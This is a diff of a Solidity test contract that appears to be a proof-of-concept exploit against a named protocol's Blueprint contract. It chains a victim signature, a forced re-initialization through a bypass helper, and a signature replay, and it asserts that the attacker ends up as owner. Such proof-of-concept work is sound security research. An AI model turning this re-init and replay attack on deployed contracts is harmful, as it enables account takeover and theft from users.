@@ -1,46 +1,61 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
 
 contract Exploit_230_L10_r1 is ExhibitHarness {
-    string constant PARAM = "eyJ0eXBlIjoiREEiLCJsYXRlbmN5Ijo1fQ";
-    string constant URL = "app.crestal.network";
+    uint256 private constant VICTIM_PK = 0xA11CE;
+    address private constant ATTACKER = address(0xB0B);
+    bytes32 private constant PROJECT_ID = bytes32(uint256(0x1234));
+    string private constant PROPOSAL = "base64Proposal";
+    string private constant SERVER_URL = "app.crestal.network";
 
-    function _victimSig() internal view returns (bytes memory sig, address signer) {
-        bytes32 digest = blueprint.getRequestProposalDigest(projectId, PARAM, URL);
-        uint256 pk = 0xA11CE;
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
-        return (abi.encodePacked(r, s, v), vm.addr(pk));
+    function _signVictim() private returns (bytes memory sig) {
+        bytes32 digest = blueprint.getRequestDeploymentDigest(PROJECT_ID, PROPOSAL, SERVER_URL);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(VICTIM_PK, digest);
+        sig = abi.encodePacked(r, s, v);
+    }
+
+    function _replay(bytes memory sig) private {
+        vm.prank(ATTACKER);
+        blueprint.createProjectIDAndDeploymentRequestWithSig(PROJECT_ID, PROPOSAL, SERVER_URL, sig);
+    }
+
+    function _attemptReinit() private returns (bool) {
+        vm.prank(ATTACKER);
+        return _bypass(
+            "reinitializeBlueprintV5",
+            address(blueprint),
+            abi.encodeWithSignature("initialize()")
+        );
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _impact("cond_victim_signature", 1);
 
-        (bytes memory sig, address victim) = _victimSig();
+        address victim = vm.addr(VICTIM_PK);
         _victim(victim);
-        address attacker = makeAddr("attacker");
-        _attacker(attacker);
+        _attacker(ATTACKER);
+        _protocol(address(blueprint));
 
-        // 1) Legitimate gasless submission of the victim's signed request by a relayer
-        vm.prank(attacker);
-        blueprint.createProjectIDAndProposalRequestWithSig(projectId, PARAM, URL, sig);
+        bytes memory sig = _signVictim();
 
-        // 2) Attacker re-initializes the contract (claimed: no initializer guard) to reset EIP712/owner state
-        bool okInit = _bypass(
-            "reinitializeProxy",
-            address(blueprint),
-            abi.encodeCall(BlueprintV5.initialize, ())
-        );
-        assertTrue(okInit, "re-initialization blocked");
+        // Victim's signature is consumed once through a normal relayer flow.
+        _replay(sig);
 
-        // 3) Replay the same victim signature after state reset
-        bool okReplay = _bypass(
-            "replayProposalSig",
-            address(blueprint),
-            abi.encodeCall(
-                BlueprintCore.createProjectIDAndProposalRequestWithSig, (projectId, PARAM, URL, sig)
-            )
-        );
-        assertTrue(okReplay, "signature replay blocked");
+        bytes32 digestBefore = blueprint.getRequestDeploymentDigest(PROJECT_ID, PROPOSAL, SERVER_URL);
+        address eipBefore = blueprint.getEIP712ContractAddress();
+
+        bool ok = _attemptReinit();
+        assertTrue(ok, "reinit failed");
+
+        bytes32 digestAfter = blueprint.getRequestDeploymentDigest(PROJECT_ID, PROPOSAL, SERVER_URL);
+        address eipAfter = blueprint.getEIP712ContractAddress();
+        assertTrue(digestAfter != digestBefore || eipAfter != eipBefore, "domain unchanged");
+
+        // If re-init reset state, the old victim signature becomes replayable.
+        _replay(sig);
+        assertEq(blueprint.owner(), ATTACKER, "attacker not owner");
     }
 }
